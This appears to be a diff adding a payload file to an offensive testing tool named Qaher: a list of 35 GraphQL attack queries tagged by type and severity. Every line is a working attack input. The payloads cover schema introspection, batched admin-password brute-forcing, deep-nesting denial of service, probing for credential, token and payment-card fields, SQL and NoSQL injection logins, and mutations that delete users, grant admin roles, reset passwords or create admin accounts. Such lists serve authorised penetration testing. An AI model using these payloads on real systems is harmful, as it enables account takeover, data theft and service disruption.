@@ -1,0 +1,57 @@
+# ======================================================
+# GraphQL Payloads - GraphQL API Attack Library
+# Description: Introspection, batching, deep nesting, field suggestions, auth bypass, mutation abuse
+# Count: 35 payloads
+# Usage: qaher -target URL -payload payloads/graphql.txt -type graphql
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|method|severity
+
+# ========== Introspection Queries (5) ==========
+query{__schema{types{name fields{name type{name kind}}}}}|introspection|full_schema|high
+query{__schema{queryType{name}mutationType{name}subscriptionType{name}}}|introspection|type_names|high
+query{__type(name:"User"){name fields{name type{name kind}}}|introspection|user_type|high
+query{__schema{directives{name description locations}}}|introspection|directives|medium
+fragment FullType on __Type{kind name fields{name args{...InputValue}type{...TypeRef}}inputs{...InputValue}interfaces{...TypeRef}enumValues{name}}fragment InputValue on __InputValue{name type{...TypeRef}defaultValue}fragment TypeRef on __Type{kind name ofType{kind name ofType{kind name ofType{kind name}}}}query{__schema{types{...FullType}}}|introspection|full_schema_fragment|critical
+
+# ========== Batching Attacks (5) ==========
+[{query:"query{user(id:1){name email password}}"},{query:"query{user(id:2){name email password}}"}]|batching|array_batch|critical
+[{"query":"query{user(id:1){name}}"},{"query":"query{user(id:2){name}}"},{"query":"query{user(id:3){name}}"},{"query":"query{user(id:4){name}}"}]|batching|four_batch|critical
+query{user1:user(id:1){name email}user2:user(id:2){name email}user3:user(id:3){name email}user4:user(id:100){name email}}|batching|aliased_batch|critical
+{query:"query{__typename}user1:user(id:1){password}user2:user(id:2){password}user3:user(id:3){password}}|batching|password_batch|critical
+{query:"mutation{login(input:{username:\"admin\",password:\"test1\"}){token}}login2:login(input:{username:\"admin\",password:\"test2\"}){token}}"}|batching|brute_batch|critical
+
+# ========== Deep Nest Queries (5) ==========
+query{user(id:1){posts{comments{user{posts{comments{user{name}}}}}}}}|deep_nest|five_level|high
+query{user(id:1){friends{user{friends{user{friends{user{friends{user{friends{user{name}}}}}}}}}}}}|deep_nest|friend_recursion|critical
+query{allUsers{edges{node{posts{edges{node{comments{edges{node{user{posts{edges{node{title}}}}}}}}}}}}}}|deep_nest|pagination|critical
+query{search(term:"*"){results{__typename...on User{posts{comments{likes{user{profile{picture{url}}}}}}}...on Post{comments{user{posts{comments{user{name}}}}}}}}}|deep_nest|search_recursive|critical
+query{__schema{types{fields{type{fields{type{fields{type{fields{type{name}}}}}}}}}}}|deep_nest|schema_depth|high
+
+# ========== Field Suggestions (5) ==========
+query{user(id:1){__typename name email password passwd pwd pass secret token apiKey api_key apikey accesstoken access_token admin isAdmin role roles permission permissions}}|field_suggestion|credential_fields|critical
+query{user(id:1){creditcard ssn socialsecurity taxid bankaccount routing ccnumber cvv}}|field_suggestion|pii_fields|critical
+query{user(id:1){resetToken resetPasswordToken passwordReset verificationToken csrf csrfToken nonce}}|field_suggestion|token_fields|critical
+query{user(id:1){session sessionToken rememberToken authToken refreshToken idToken}}|field_suggestion|session_fields|critical
+query{user(id:1){debug internal hidden private secretFlag flag test demo sample}}|field_suggestion|debug_fields|critical
+
+# ========== Auth Bypass (5) ==========
+query{__typename}|auth_bypass|typename_test|high
+query{user(id:1){name}}|auth_bypass|single_field|high
+mutation{login(username:"admin",password:"admin"){token}}|auth_bypass|admin_creds|critical
+mutation{login(username:"' OR 1=1--",password:"test"){token}}|auth_bypass|sqli_login|critical
+mutation{login(username:"admin",password:"{$\"ne\":null}"){token}}|auth_bypass|nosqli_login|critical
+
+# ========== Mutation Abuse (5) ==========
+mutation{deleteUser(id:1)}|mutation_abuse|delete|critical
+mutation{updateUser(id:1,input:{role:"admin"})}|mutation_abuse|role_escalation|critical
+mutation{changePassword(id:1,newPassword:"hacked123")}|mutation_abuse|password_change|critical
+mutation{resetPassword(email:"admin@target.com")}|mutation_abuse|password_reset|high
+mutation{createUser(input:{username:"evil",password:"evil123",role:"admin"})}|mutation_abuse|user_creation|critical
+
+# ========== Additional (5) ==========
+{query:"query{user(id:1){...Frag}}fragment Frag on User{name email password}"}|fragment|auto_fragment|critical
+query{user(id:[1,2,3,4,5]){name email}}|variation|array_ids|high
+query{user(id:null){name}}|variation|null_id|high
+query{user(id:true){name}}|variation|boolean_id|high
+query{user(id:"admin"){name}}|variation|string_id|high
